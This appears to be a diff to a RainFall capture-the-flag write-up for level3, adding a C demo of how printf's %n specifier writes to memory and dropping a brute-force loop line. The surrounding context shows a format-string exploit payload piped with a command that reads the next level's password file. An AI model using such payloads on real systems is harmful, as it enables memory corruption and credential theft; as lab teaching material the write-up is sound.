@@ -100,6 +100,19 @@ b209ea91ad69ef36f2cf0fcbbc24c739fd10464cf545b20bea8572ebdc3c36fa
 > 64/4=16
 > Offset between 4 and 19 could be used to write 64 bytes.
 
+
+The following example how `%n` works.
+ ```c
+#include <stdio.h>
+int main(void)
+{
+  int m = 0;
+  printf("%d\n", m);
+  printf("hello%n\n", &m);
+  printf("%d\n", m);
+}
+```
+
 Exploit and log on to the next level.
 
 ```gdb
@@ -107,5 +120,4 @@ level3@RainFall:~$ (python -c "print '\x8c\x98\x04\x08'*16 + '%4\$n'"; echo "cat
 �����������������
 Wait what?!
 b209ea91ad69ef36f2cf0fcbbc24c739fd10464cf545b20bea8572ebdc3c36fa
-level3@RainFall:~$ for i in {4..19}; do echo $i; (python -c "print '\x8c\x98\x04\x08'*16 + '%$i\$n'"; echo "cat /home/user/level4/.pass") | ./level3; done
 ```
